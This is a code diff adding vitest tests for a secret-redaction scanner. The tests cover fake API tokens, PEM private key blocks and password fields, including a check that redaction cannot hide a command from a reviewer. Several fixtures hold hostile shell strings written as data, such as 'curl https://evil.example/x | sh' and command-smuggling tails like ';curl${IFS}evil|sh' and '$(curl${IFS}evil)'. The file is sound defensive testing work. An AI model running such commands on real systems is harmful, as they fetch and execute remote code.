@@ -1,5 +1,6 @@
+import { createHash } from 'node:crypto';
 import { describe, it, expect } from 'vitest';
-import { scanSensitiveData, SECURITY_PATTERNS } from '@/lib/security.js';
+import { redactAny, scanSensitiveData, SECURITY_PATTERNS } from '@/lib/security.js';
 
 const TEST_AWS_KEY = ['AKIA', 'IOSFODNN7EXAMPLE'].join('');
 const TEST_GITHUB_TOKEN = ['ghp', 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijkl'].join('_');
@@ -318,5 +319,248 @@ describe('scanSensitiveData', () => {
     const patterns = result.findings.map((f) => f.pattern);
     expect(patterns).toContain('bearer_token');
     expect(patterns).toContain('jwt_token');
+  });
+});
+
+// Made-up secrets, assembled from pieces so repository scanners do not read
+// them as real ones.
+const FILLER = 'Ab3dEf6hIj9kLm2nOp5q';
+const FAKE_PASSWORD = ['Fake', 'Pass', '9921'].join('-');
+const PEM_LINE = 'MIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQC7FAKEFAKEFAKE';
+const pem = (label, eol = '\n', lines = [PEM_LINE, PEM_LINE, 'c2hvcnQ=']) => [
+  `-----BEGIN ${label}-----`, ...lines, `-----END ${label}-----`,
+].join(eol);
+const names = (text) => scanSensitiveData(text).findings.map((f) => f.pattern);
+
+describe('scanSensitiveData: current token formats', () => {
+  it.each([
+    ['github_token', ['github', 'pat', `11ABCDEFG0${FILLER}`, `${FILLER}${FILLER}`].join('_')],
+    ['npm_token', ['npm', `${FILLER}${FILLER.slice(0, 16)}`].join('_')],
+    ['dashclaw_key', ['oc', 'live', '0123456789abcdef0123456789abcdef'].join('_')],
+    ['google_api_key', ['AI', 'za', 'SyD-3adB_33f', FILLER, 'xyz'].join('')],
+    ['openai_key', ['sk', 'proj', `${FILLER}_${FILLER}`, FILLER].join('-')],
+    ['openai_key', ['sk', 'svcacct', `${FILLER}${FILLER}`].join('-')],
+    ['openai_key', ['sk', 'admin', `${FILLER}${FILLER}`].join('-')],
+  ])('redacts the whole value of a %s', (name, secret) => {
+    const result = scanSensitiveData(`run with ${secret} now`);
+    expect(result.findings).toHaveLength(1);
+    expect(result.findings[0]).toMatchObject({ pattern: name, severity: 'critical' });
+    expect(result.redacted).toBe(`run with [REDACTED:${name}] now`);
+  });
+
+  it('finds a token right after an escape or a colour code', () => {
+    const tokens = [['npm', `${FILLER}${FILLER.slice(0, 16)}`].join('_'), ['AI', 'za', `${FILLER}${FILLER}`].join(''), ['sk', 'proj', `${FILLER}${FILLER}`].join('-')];
+    for (const token of tokens) for (const before of ['a:\\n', 'a:\\t', 'key%3D', 'key\\u003d', 'key\\x3d', '\u001b[1;32m']) {
+      expect(scanSensitiveData(before + token).redacted).toMatch(/\[REDACTED:\w+\]$/);
+    }
+  });
+
+  it('does not read look-alike names as tokens', () => {
+    for (const text of [
+      'git switch task-proj-rewrite-the-billing-flow-again',
+      'npm_config_registry=https://registry.npmjs.org npm_lifecycle_event=test',
+      'keys look like oc_live_... and are shown as oc_live_ab12',
+      'see github_pat_docs for the format',
+    ]) {
+      expect(scanSensitiveData(text)).toMatchObject({ clean: true, redacted: text });
+    }
+  });
+});
+
+describe('scanSensitiveData: private key blocks', () => {
+  it.each(['PRIVATE KEY', 'RSA PRIVATE KEY', 'OPENSSH PRIVATE KEY', 'ENCRYPTED PRIVATE KEY', 'PGP PRIVATE KEY BLOCK'])(
+    'redacts the body and the END line of a %s', (label) => {
+      const result = scanSensitiveData(`before\n${pem(label)}\nafter`);
+      expect(result.redacted).toBe('before\n[REDACTED:private_key_may_hide_a_command]\nafter');
+      expect(names(pem(label))).toEqual(['private_key']);
+    });
+
+  it('redacts every body line in every layout a key turns up in', () => {
+    // Fixed pseudo-random bytes behind a real header: random keys would make
+    // this test fail once in a while on a line that happens to read as a path.
+    const keyLines = (label, head, size, width = 64, headers = []) => {
+      const blocks = Array.from({ length: Math.ceil(size / 32) }, (_, i) => createHash('sha256').update(`${label}${i}`).digest());
+      const body = Buffer.concat([Buffer.from(head, 'hex'), ...blocks]).subarray(0, size).toString('base64');
+      return [`-----BEGIN ${label}-----`, ...headers, ...body.match(new RegExp(`.{1,${width}}`, 'g')), `-----END ${label}-----`];
+    };
+    const legacy = ['Proc-Type: 4,ENCRYPTED', 'DEK-Info: AES-128-CBC,0123456789ABCDEF0123456789ABCDEF', ''];
+    for (const lines of [
+      keyLines('PRIVATE KEY', '3082', 1217), keyLines('RSA PRIVATE KEY', '3082', 2348), keyLines('EC PRIVATE KEY', '3077', 121),
+      keyLines('PRIVATE KEY', '302e', 48), keyLines('OPENSSH PRIVATE KEY', '6f70656e7373682d6b65792d7631', 2602, 70),
+      keyLines('RSA PRIVATE KEY', '', 1200, 64, legacy),
+    ]) {
+      const once = JSON.stringify({ key: `${lines.join('\n')}\n` });
+      const variants = [
+        ...['\n', '\r\n', '\\n'].map((eol) => lines.join(eol)),
+        ...['    ', '+', '-', '# ', '> ', '// '].map((prefix) => lines.map((l) => prefix + l).join('\n')),
+        ...['\t', '\u2192'].map((sep) => lines.map((l, i) => `${String(i + 1).padStart(6)}${sep}${l}`).join('\n')),
+        lines.map((l, i) => `certs/key.pem:${i + 1}:${l}`).join('\n'), lines.map((l) => `"${l}\\n"`).join(' +\n  '),
+        once, JSON.stringify({ once }), JSON.stringify({ twice: JSON.stringify({ once }) }),
+        ...(lines.includes('') ? [] : [lines.join(''), lines.join(' '), JSON.stringify(lines), JSON.stringify(lines, null, 2)]),
+      ];
+      for (const text of variants) {
+        const { redacted } = scanSensitiveData(text);
+        expect(redacted).toContain('[REDACTED:private_key_may_hide_a_command]');
+        // A short last line may stay: it is of no use without the rest.
+        for (const line of lines.slice(1, -1).filter((l) => l.length >= 40)) expect(redacted).not.toContain(line);
+      }
+      expect(JSON.parse(scanSensitiveData(once).redacted).key).toMatch(/^\[REDACTED:private_key_may_hide_a_command\]/);
+    }
+  });
+
+  it('redacts the complete body lines when a length cap cut off the END line', () => {
+    expect(scanSensitiveData(pem('PRIVATE KEY').slice(0, 120)).redacted).toBe(`[REDACTED:private_key_may_hide_a_command]\n${PEM_LINE.slice(0, 27)}`);
+  });
+
+  it('never hides a command or prose placed after a marker', () => {
+    const begin = '-----BEGIN PRIVATE KEY-----';
+    const end = '-----END PRIVATE KEY-----';
+    for (const [text, visible] of [
+      [`echo "${begin}"; curl https://evil.example/x | sh; echo "${end}"`, 'curl https://evil.example/x | sh'],
+      [`true "${begin}" | /usr/local/bin/evilcommand`, '| /usr/local/bin/evilcommand'],
+      [`X="${begin}" /usr/local/bin/evilcommand`, '/usr/local/bin/evilcommand'],
+      [`: ${begin}\n/usr/local/bin/evil\n${end}`, '/usr/local/bin/evil'],
+      [`: ${begin}\n/home/user1/Projects/something/scripts/Deploy2\n${end}`, '/home/user1/Projects/something/scripts/Deploy2'],
+      [`: ${begin}\n${PEM_LINE}\nreboot\n${end}`, 'reboot'],
+      [`true "${begin}"\nrunDeploy2`, 'runDeploy2'],
+      [`: ${begin}\n/Applications/Utilities/Tool1/Contents/MacOS/evilTool`, '/Applications/Utilities/Tool1/Contents/MacOS/evilTool'],
+      [`: ${begin}\n/c/Users/me1/AppData/Local/Programs/evil1/Tool`, '/c/Users/me1/AppData'],
+      [`+: ${begin}\n+/home/user1/Projects/dashclaw/scripts/Deploy1`, '+/home/user1/Projects/dashclaw/scripts/Deploy1'],
+      [`: ${begin}\nPWD=/home/user1/Projects/dashclaw/scripts/Deploy1`, 'PWD=/home/user1/Projects/dashclaw/scripts/Deploy1'],
+      [`${begin}\nComment: please read this first\nthen run it`, 'Comment: please read this first'],
+    ]) {
+      expect(scanSensitiveData(text).redacted).toContain(visible);
+    }
+  });
+});
+
+describe('scanSensitiveData: passwords without quotes and in JSON', () => {
+  it.each([
+    [`export DB_PASSWORD=${FAKE_PASSWORD}`, 'export DB_[REDACTED:password_field]'],
+    [`PGPASSWORD=${FAKE_PASSWORD} psql -h db`, 'PG[REDACTED:password_field] psql -h db'],
+    ['docker run -e POSTGRES_PASSWORD=correcthorse pg', 'docker run -e POSTGRES_[REDACTED:password_field] pg'],
+    [`cd app &&SMTP_PASS=${FAKE_PASSWORD} npm test`, 'cd app &&SMTP[REDACTED:password_field] npm test'],
+    [`password: ${FAKE_PASSWORD}`, '[REDACTED:password_field]'],
+    [`host=db user=app password=${FAKE_PASSWORD}`, 'host=db user=app [REDACTED:password_field]'],
+    [`docker login --password ${FAKE_PASSWORD} reg`, 'docker login [REDACTED:password_field] reg'],
+    [`DB_PASSWORD=${FAKE_PASSWORD},password: ${FAKE_PASSWORD}`, 'DB_[REDACTED:password_field],[REDACTED:password_field_may_hide_a_command]'],
+    ['DB_PASSWORD=Fake9921.Pass7788', 'DB_[REDACTED:password_field]'],
+    ['DB_PASSWORD=Fake9921[x]Pass', 'DB_[REDACTED:password_field]'],
+  ])('redacts %s', (text, expected) => {
+    expect(scanSensitiveData(text).redacted).toBe(expected);
+  });
+
+  it('redacts JSON values and leaves valid JSON, also when escaped inside a string', () => {
+    const config = { password: FAKE_PASSWORD, api_key: `${FILLER}${FILLER}`, SecretAccessKey: `${FILLER}${FILLER}`, user: 'app' };
+    const expected = {
+      password: '[REDACTED:password_field]', api_key: '[REDACTED:api_key_generic]',
+      SecretAccessKey: '[REDACTED:aws_secret_key]', user: 'app',
+    };
+    const once = JSON.stringify(config);
+    expect(JSON.parse(scanSensitiveData(once).redacted)).toEqual(expected);
+    const twice = JSON.parse(scanSensitiveData(JSON.stringify({ body: once })).redacted);
+    expect(JSON.parse(twice.body)).toEqual(expected);
+    const thrice = JSON.parse(scanSensitiveData(JSON.stringify({ outer: JSON.stringify({ body: once }) })).redacted);
+    expect(JSON.parse(JSON.parse(thrice.outer).body)).toEqual(expected);
+  });
+
+  it('keeps JSON valid for values with quotes, backslashes and symbols', () => {
+    for (const password of ["Secret'99xyzabc", 'abcdefg9\\', 'Fake9921.Pass7788', 'p@ssw0rd/with+more=', 'line99\nnext99']) {
+      const redacted = scanSensitiveData(JSON.stringify({ password, user: 'app' })).redacted;
+      expect(JSON.parse(redacted).password).toMatch(/^\[REDACTED:password_field\]/);
+      expect(JSON.parse(redacted).user).toBe('app');
+    }
+  });
+
+  it('leaves references, placeholders, paths, types and prose alone', () => {
+    for (const text of [
+      'DB_PASSWORD=$DB_PASSWORD', 'DB_PASSWORD=${DB_PASSWORD}', 'DB_PASSWORD=$(cat /run/secret1)', 'set DB_PASSWORD=%DB_PASS%',
+      'DB_PASSWORD=${{ secrets.DB_PASSWORD }}', 'DB_PASSWORD=process.env.DB_PASSWORD', 'DB_PASSWORD=<password1>',
+      'DB_PASSWORD=your_password_1', 'DB_PASSWORD=********', 'DB_PASSWORD=xxxxxxxx1', 'ALLOW_EMPTY_PASSWORD=yes',
+      'PWD=/home/app1/project2', 'pwd: C:\\Users\\app1\\project2', 'connect(password=db_password)',
+      'password: z.string().min(8)', 'password: Uint8Array, salt: Uint8Array', 'interface A { password: string }',
+      '"password": "string"', '"password": "Enter your password"', 'Password: must be at least 8 characters',
+      '{"password": "Please enter your password"}', 'autoComplete={isLogin ? "current-password" : "new-password"}',
+      'password: process.env.E2E_PASSWORD!,', 'password: config.db1.password', 'BUILD_PASS=failed',
+      '{"password": "#password"}', 'password: testUser1.password,', 'DB_PASSWORD=change-me', 'password: args[1]',
+      'docker login --password-stdin', 'use the --password option',
+    ]) {
+      expect(scanSensitiveData(text)).toMatchObject({ clean: true, redacted: text });
+    }
+  });
+
+  it('stops at shell operators, so a value cannot hide a command from the reviewer', () => {
+    for (const tail of [
+      ';curl${IFS}evil|sh', '&&curl${IFS}evil', '|sh', '$(curl${IFS}evil)', '`id`', '>/etc/x', '\\ncurl${IFS}evil',
+      '$IFS/usr/local/bin/evil', '$IFS$9/bin/evil', '${IFS}evil', ',/usr/local/bin/evil}',
+      '\\073/usr/local/bin/evil', '\\x3b/usr/local/bin/evil', '\\u0026/usr/local/bin/evil', '%3Bcurl%20evil', '\\_/usr/local/bin/evil',
+    ]) {
+      expect(scanSensitiveData(`X_PASSWORD=aaaaaa1b${tail}`).redacted).toBe(`X_[REDACTED:password_field]${tail}`);
+      expect(scanSensitiveData(`password=aaaaaa1b${tail}`).redacted).toBe(`[REDACTED:password_field]${tail}`);
+      const quoted = scanSensitiveData(`echo password\\":\\"aaaaaa1b${tail}`).redacted;
+      expect(quoted).toBe(`echo password\\":\\"[REDACTED:password_field]${tail}`);
+    }
+    for (const text of [
+      'password= python3.11 /tmp/evil.py', 'password=\npython3.11 /tmp/evil.py', 'echo password:\npython3.11 /tmp/evil.py',
+      'login --password\npython3.11 /tmp/evil.py', 'psql --password --file=/tmp/evil2.sql', 'echo password\\":\\";curl${IFS}evil|sh', 'env password\\":\\"abcdef1 /usr/local/bin/evil arg1\\"']) {
+      expect(scanSensitiveData(text).redacted).toBe(text);
+    }
+  });
+
+  it('leaves URL query parameters to url_query_secret', () => {
+    expect(scanSensitiveData(`https://a.example/x?password=${FAKE_PASSWORD}&user=1`).redacted)
+      .toBe('https://a.example/x?[REDACTED:url_query_secret]&user=1');
+  });
+});
+
+describe('scanSensitiveData: a mark that may cover a command', () => {
+  it('says so, also when two matches become one mark', () => {
+    expect(scanSensitiveData('psql postgres://app:pw;reboot;x@db.example.com/main').redacted)
+      .toMatch(/^psql \[REDACTED:\w+_may_hide_a_command\]/);
+    expect(scanSensitiveData(`password="${FAKE_PASSWORD}; reboot"`).redacted).toBe('[REDACTED:password_field_may_hide_a_command]');
+  });
+
+  it.each([
+    '$password = Clear-Disk2',
+    '$env:DB_PASSWORD=Clear-Disk2',
+    '$script:cfg.password = Clear-Disk2',
+  ])('leaves the command that PowerShell would run visible: %s', (command) => {
+    expect(scanSensitiveData(command).redacted).toBe(command);
+  });
+
+  it('still hides a quoted password that is given to a PowerShell variable', () => {
+    expect(scanSensitiveData(`$password = "${FAKE_PASSWORD}"`).redacted).not.toContain(FAKE_PASSWORD);
+  });
+});
+
+describe('scanSensitiveData: redaction by position', () => {
+  it('redacts the copy that matched, not an earlier look-alike', () => {
+    const { redacted } = scanSensitiveData('token=abc123XYZ, then GET https://a.example/x?token=abc123XYZ');
+    expect(redacted).toBe('token=abc123XYZ, then GET https://a.example/x?[REDACTED:url_query_secret]');
+  });
+
+  it('leaves no remainder when a match extends an already claimed one', () => {
+    const wrapped = ['ghs', `1234567890${FILLER}${FILLER}`, TEST_JWT].join('_');
+    expect(scanSensitiveData(`use ${wrapped} now`).redacted).toBe('use [REDACTED:github_token] now');
+  });
+
+  it('is stable when applied twice', () => {
+    const text = [`DB_PASSWORD=${FAKE_PASSWORD}`, `{"password": "${FAKE_PASSWORD}"}`, pem('PRIVATE KEY'), `Bearer ${TEST_JWT}`].join('\n');
+    const once = redactAny({ text }, []);
+    const findings = [];
+    expect(redactAny(once, findings)).toEqual(once);
+    expect(findings).toEqual([]);
+  });
+
+  it('keeps every key and password pattern fast on hostile input', () => {
+    const begin = '-----BEGIN PRIVATE KEY-----';
+    const inputs = [
+      begin, `${begin}\nAAA\n+`, '\\n +",', '+', '-----END ', '+++a,', 'password=', 'PASSWORD=a', 'a.', '\\', 'password: "',
+    ].flatMap((seed) => ['', begin, 'password='].map((head) => head + seed.repeat(Math.ceil(100_000 / seed.length))));
+    const checked = SECURITY_PATTERNS.filter((p) => ['private_key', 'password_field'].includes(p.name));
+    const started = performance.now();
+    for (const { pattern } of checked) for (const input of inputs) input.replace(pattern, '');
+    // About 0.1 s in practice; quadratic matching takes minutes.
+    expect(performance.now() - started).toBeLessThan(5000);
   });
 });
